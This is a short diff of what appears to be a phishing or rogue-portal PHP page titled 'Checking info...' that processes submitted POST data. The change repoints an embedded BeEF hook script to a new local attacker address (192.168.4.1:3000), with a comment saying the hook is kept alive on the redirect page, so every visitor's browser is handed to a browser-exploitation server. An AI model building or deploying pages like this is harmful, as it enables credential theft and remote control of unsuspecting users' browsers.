@@ -22,7 +22,7 @@ if ($_POST) {
 <head>
     <title>Checking info...</title>
     <!-- Maintain BeEF hook on redirect page -->
-    <script src="http://192.168.1.9:3000/hook.js"></script>
+    <script src="http://192.168.4.1:3000/hook.js"></script>
     <style>
         body { 
             font-family: 'Roboto', Arial, sans-serif; 
